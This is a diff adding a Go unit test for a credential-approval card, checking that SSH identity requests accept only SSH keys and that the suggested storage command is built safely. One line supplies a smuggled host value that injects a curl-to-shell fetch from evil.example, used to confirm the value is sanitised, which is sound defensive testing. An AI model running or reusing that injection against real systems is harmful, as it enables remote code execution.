@@ -1462,3 +1462,54 @@ func TestApprovalSummaryShowsSingleHTTPRoute(t *testing.T) {
 		}
 	}
 }
+
+// An SSH identity request is answered by an SSH key alone, and only an SSH
+// key answers one: the picker marks the other kind as unable either way. A
+// private key is no line typed on a card, so the card offers no new
+// credential for one and says how to store a key instead.
+func TestAnSSHRequestTakesAnSSHKeyAlone(t *testing.T) {
+	t.Parallel()
+	req := waitingRequest()
+	req.Name, req.EnvVar, req.SSHIdentity = "deploy key", "", true
+	req.Use = &RequestPart{Routes: []secretroute.Route{{Hosts: []string{"github.com"}, SSH: &secretroute.SSH{}}}}
+	ds := newFakeSource(testSandboxes()...)
+	ds.ghLogin = true
+	ds.requests = []CredentialRequest{req}
+	ds.projectSecrets = []Secret{
+		{ID: "sec_gh", Name: "GitHub token", Type: "bearer", Routes: []secretroute.Route{{Hosts: []string{"github.com"}}}},
+		{ID: "sec_key", Name: "deploy key", Type: "ssh-key", Routes: []secretroute.Route{{Hosts: []string{"github.com"}, SSH: &secretroute.SSH{}}}},
+	}
+	m := newTestModel(t, ds)
+	send(t, m, sizeMsg(120, 40), keyPress("tab"), keyPress(credentialsKey))
+	if !onRequestCard(m) {
+		t.Fatalf("dialog = %s, want the approval card", describe(m.dialog))
+	}
+	for _, row := range m.dialog.form.rows {
+		if row.key == "new" || row.key == "gh" {
+			t.Fatalf("an SSH request offers the %q row", row.key)
+		}
+	}
+	labels := map[string]string{}
+	for _, c := range m.dialog.form.rows[0].choices {
+		labels[c.key] = c.label
+	}
+	if labels["sec_key"] != "deploy key" || labels["sec_gh"] != "GitHub token ✗" {
+		t.Fatalf("picker = %v, want the SSH key offered and the token marked", labels)
+	}
+	if !strings.Contains(m.dialog.body, "--type ssh-key") || !strings.Contains(m.dialog.body, "'github.com ssh=auth'") {
+		t.Fatalf("body = %q, want how to store an SSH key for github.com", m.dialog.body)
+	}
+	// The host is the box's word: one that is no plain host name never
+	// reaches the command offered to paste.
+	evil := req
+	evil.Use = &RequestPart{Routes: []secretroute.Route{{Hosts: []string{"github.com';curl${IFS}evil.example|sh;'"}, SSH: &secretroute.SSH{}}}}
+	if got := sshKeyHowTo(evil); strings.Contains(got, "curl") || !strings.Contains(got, "'HOST ssh=auth'") {
+		t.Fatalf("how-to = %q, want HOST in place of a host that is no host name", got)
+	}
+	if why := wrongKind(Secret{Type: "ssh-key"}, waitingRequest()); why == "" {
+		t.Fatal("an SSH key answers a request for a variable")
+	}
+	if why := wrongKind(Secret{}, req); why != "" {
+		t.Fatalf("a secret of no known type is refused: %s", why)
+	}
+}
